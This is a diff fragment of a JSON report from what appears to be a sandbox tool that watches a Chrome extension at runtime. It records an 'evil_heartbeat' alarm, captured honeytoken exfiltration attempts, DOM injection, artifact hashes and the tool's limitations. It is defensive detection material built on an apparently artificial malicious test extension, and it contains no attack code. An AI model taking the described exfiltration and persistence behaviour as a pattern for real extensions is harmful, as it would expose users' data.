+        "scenario": "popup",
+        "url": null,
+        "label": "post-run",
+        "keys": [
+          "_cfg_v",
+          "_installedAt",
+          "_uid"
+        ],
+        "preview": {
+          "_cfg_v": 1,
+          "_installedAt": 1796890094132,
+          "_uid": "sim-device-001"
+        }
+      },
+      "truncated": false
+    },
+    {
+      "evidence_id": "dynamic_ev_0019",
+      "type": "runtime_event",
+      "claim": "只读快照 (post-run): 检测到 1 个 chrome.alarms 定时任务 [evil_heartbeat]",
+      "artifact_id": "artifact_runtime_log_001",
+      "location": {
+        "timestamp": "2026-12-10T16:08:19.884+08:00",
+        "context": "extension_runtime",
+        "page": null,
+        "record_id": "event_0019"
+      },
+      "text": null,
+      "data": {
+        "event_type": "alarms_snapshot",
+        "scenario": "popup",
+        "url": null,
+        "label": "post-run",
+        "alarms": [
+          {
+            "name": "evil_heartbeat",
+            "scheduledTime": 1796890994154.055,
+            "periodInMinutes": 15
+          }
+        ]
+      },
+      "truncated": false
+    },
+    {
+      "evidence_id": "dynamic_ev_0020",
+      "type": "runtime_event",
+      "claim": "Service Worker 停止或挂起: chrome-extension://ammepcbnhlgdmkhhkadcbkjlgjcangce/service-worker.js",
+      "artifact_id": "artifact_runtime_log_001",
+      "location": {
+        "timestamp": "2026-12-10T16:08:19.933+08:00",
+        "context": "service_worker",
+        "page": "chrome-extension://ammepcbnhlgdmkhhkadcbkjlgjcangce/service-worker.js",
+        "record_id": "event_0020"
+      },
+      "text": null,
+      "data": {
+        "event_type": "service_worker_stopped",
+        "scenario": "popup",
+        "url": "chrome-extension://ammepcbnhlgdmkhhkadcbkjlgjcangce/service-worker.js"
+      },
+      "truncated": false
+    }
+  ],
+  "artifacts": [
+    {
+      "artifact_id": "artifact_runtime_log_001",
+      "kind": "log",
+      "path": "C:/Users/irving/.gemini/antigravity/scratch/dynamic-poc/examples/agent-tools/partial/artifacts/runtime_events.jsonl",
+      "sha256": "47e1b88a111b592e0909999d3283e66dd5f6c7748c54b6598be40d3ff4f5765a",
+      "size_bytes": 17459
+    },
+    {
+      "artifact_id": "artifact_network_log_001",
+      "kind": "network_log",
+      "path": "C:/Users/irving/.gemini/antigravity/scratch/dynamic-poc/examples/agent-tools/partial/artifacts/network_log.jsonl",
+      "sha256": "736c9caa5081bfcfca3ebcfa228fd6fd723b2945905561a4b21973d2dd06b18e",
+      "size_bytes": 8548
+    },
+    {
+      "artifact_id": "artifact_raw_report_001",
+      "kind": "other",
+      "path": "C:/Users/irving/.gemini/antigravity/scratch/dynamic-poc/examples/agent-tools/partial/artifacts/raw_report_v2.json",
+      "sha256": "85a60d6732a24615ef1f301ffe1cfde7f0e6ca8057f01a4e82d5ea9ff58956da",
+      "size_bytes": 33860
+    },
+    {
+      "artifact_id": "artifact_screenshot_001",
+      "kind": "screenshot",
+      "path": "C:/Users/irving/.gemini/antigravity/scratch/dynamic-poc/examples/agent-tools/partial/artifacts/screenshots/01-install-unsolicited-tab-1.png",
+      "sha256": "cab7b47646d37bbc5ea924d02381280cba1ea25d955e9256b922f885f3e47fbd",
+      "size_bytes": 21812
+    },
+    {
+      "artifact_id": "artifact_screenshot_002",
+      "kind": "screenshot",
+      "path": "C:/Users/irving/.gemini/antigravity/scratch/dynamic-poc/examples/agent-tools/partial/artifacts/screenshots/02-page-load.png",
+      "sha256": "da13d1e1256559f764bdf6b5bd2adcd558cea051f4b166e4ee06a52d517341cf",
+      "size_bytes": 40394
+    },
+    {
+      "artifact_id": "artifact_screenshot_003",
+      "kind": "screenshot",
+      "path": "C:/Users/irving/.gemini/antigravity/scratch/dynamic-poc/examples/agent-tools/partial/artifacts/screenshots/03-interaction-after-submit.png",
+      "sha256": "512270192ad118cf358029ddaaf46c255727e6727548a8b3e857b03be99004ae",
+      "size_bytes": 34834
+    },
+    {
+      "artifact_id": "artifact_screenshot_004",
+      "kind": "screenshot",
+      "path": "C:/Users/irving/.gemini/antigravity/scratch/dynamic-poc/examples/agent-tools/partial/artifacts/screenshots/04-popup-after-click.png",
+      "sha256": "7c719cda1ad0c0baabb79b91d1080e202c630c6835b23efc290da5d0adbb022b",
+      "size_bytes": 5100
+    }
+  ],
+  "coverage": {
+    "extension_loaded": true,
+    "observation_seconds": 6.412,
+    "observations": {
+      "network": {
+        "status": "captured",
+        "event_count": 5,
+        "reason": null
+      },
+      "honeytoken_exfil": {
+        "status": "captured",
+        "event_count": 5,
+        "reason": null
+      },
+      "dom_injection": {
+        "status": "captured",
+        "event_count": 1,
+        "reason": null
+      },
+      "runtime_message": {
+        "status": "unsupported",
+        "event_count": 0,
+        "reason": "当前采用外部无侵入 CDP 观测，未在扩展内部 Hook chrome.runtime.sendMessage / onMessage 消息体"
+      }
+    }
+  },
+  "limitations": [
+    "以未打包目录或解包后加载方式运行：chrome.runtime.onInstalled(reason=\"update\") 与 onStartup 不会触发",
+    "默认以有头模式 (headless=false) 启动独立临时 profile 运行扩展；若环境无图形界面需外部虚拟显示支持",
+    "默认开启 block_external 网络策略（拦截非回环外网连接），无法观测需要真实外网响应驱动的后继载荷",
+    "未实现 chrome.runtime.sendMessage 内容 Hook (runtime_message=false) 与逐次 storage_write Hook (storage_write=false)",
+    "仅做被动诱饵外传解码检测（URL/Base64/明文），无法解开强加密后外传的载荷",
+    "onStartup 与原生 CRX 更新(reason=update) 在未打包加载方式下不会触发；当前重点覆盖安装期(install)、页面加载、交互与弹窗运行时行为",
+    "已开启 block_external 外网阻断模式：所有非本地回环及非扩展内部网络外联均被拦截记为 blocked"
+  ],
+  "errors": [
+    {
+      "code": "UNSUPPORTED_OPERATION",
+      "message": "请求的观测类别 \"runtime_message\" 不被支持: 当前采用外部无侵入 CDP 观测，未在扩展内部 Hook chrome.runtime.sendMessage / onMessage 消息体",
+      "operation": "collect_observations",
+      "resource": "runtime_message",
+      "scope": "operation",
+      "retryable": false,
+      "details": {}
+    }
+  ]
+}
